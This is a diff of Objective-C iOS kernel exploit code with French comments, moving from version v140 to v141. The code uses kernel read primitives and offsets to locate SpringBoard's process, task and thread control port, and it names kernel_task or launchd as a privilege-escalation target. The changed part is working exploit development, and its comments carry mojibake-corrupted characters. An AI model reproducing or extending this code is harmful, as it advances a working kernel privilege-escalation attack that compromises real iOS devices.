@@ -1660,11 +1660,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v140: B1b -- MESURE PURE: ou est le port de controle du thread ?
+    // v141: B1b -- MESURE PURE: ou est le port de controle du thread ?
     //
     // L'etape 2 du duo a parcouru toute la chaine jusqu'au premier thread de
-    // SpringBoard, puis a echoue sur Ã‚Â« target first thread has no control
-    // port Ã‚Â».  Cause : task+0x50 ne contient pas le thread mais un pointeur
+    // SpringBoard, puis a echoue sur Ãƒâ€šÃ‚Â« target first thread has no control
+    // port Ãƒâ€šÃ‚Â».  Cause : task+0x50 ne contient pas le thread mais un pointeur
     // vers son champ de liste (thread_task_threads, a +0x418 d'apres la table).
     // Le duo lit donc le port a pointeur+0x460 au lieu de threadBase+0x460,
     // soit un ecart de 0x418.
@@ -1704,7 +1704,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         KRWInfo info = krw_info();
         uint64_t slide = info.kernelSlide;
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v140 slide=%#llx selfpid=%d cible=%u",
+            @"B1b_SYNC v141 slide=%#llx selfpid=%d cible=%u",
             slide, getpid(), kTargetPid]];
 
         // ===== S1: le proc de SpringBoard, par le hash PID, garde =====
@@ -1764,8 +1764,8 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         }
 
         // ===== S2: la tache, puis le pointeur de liste des threads =====
-        // v140 : la tache n'est PAS pointee, elle est EMBARQUEE a proc+0x768.
-        // v140 lisait proc+0x768 en esperant un pointeur et obtenait
+        // v141 : la tache n'est PAS pointee, elle est EMBARQUEE a proc+0x768.
+        // v141 lisait proc+0x768 en esperant un pointeur et obtenait
         // 0x2200005b -- qui est le premier mot de la tache (mesure v119).
         // Le duo, lui, calcule bien task = proc + proc_task.
         uint64_t task = targetProc + 0x768;
@@ -1789,7 +1789,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         }
 
         // ===== S3: les deux candidats, testes par la signature d'un port =====
-        // v140 : q+0x48 (l'offset que j'avais deduit) est VIDE.  Les seuls mots
+        // v141 : q+0x48 (l'offset que j'avais deduit) est VIDE.  Les seuls mots
         // canoniques autour sont q+0x28 et q+0x30.  Un ipc_port se reconnait a
         // son premier mot : 0x2200005b (mesure v119, port+0x00).
         {
@@ -1802,12 +1802,21 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         @"S3_CAND[%d] addr=%#llx non canonique", i, c]];
                     continue;
                 }
-                uint64_t first = 0;
-                int st = krw_kreadbuf(c, &first, sizeof(first));
+                // v141 : DEUX dereferencements.  v141 comparait la VALEUR du
+                // pointeur a la signature, pas le premier mot de l'objet pointe.
+                uint64_t cand = 0;
+                int st1 = krw_kreadbuf(c, &cand, sizeof(cand));
                 b1bOps++;
+                uint64_t obj = dec39(cand);
+                uint64_t first = 0;
+                int st2 = KRWStatusPrimitiveFailed;
+                if (st1 == KRWStatusOK && safe(obj)) {
+                    st2 = krw_kreadbuf(obj, &first, sizeof(first));
+                    b1bOps++;
+                }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S3_CAND[%d] q+%#x=%#llx first=%#llx st=%d isPort=%d",
-                    i, (i == 0) ? 0x28 : 0x30, c, first, st,
+                    @"S3_CAND[%d] q+%#x cand=%#llx obj=%#llx first=%#llx st=%d/%d isPort=%d",
+                    i, (i == 0) ? 0x28 : 0x30, cand, obj, first, st1, st2,
                     (first == kPortSignature) ? 1 : 0]];
             }
             [self writeRunLog:[NSString stringWithFormat:
@@ -1834,7 +1843,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v140: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v141: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
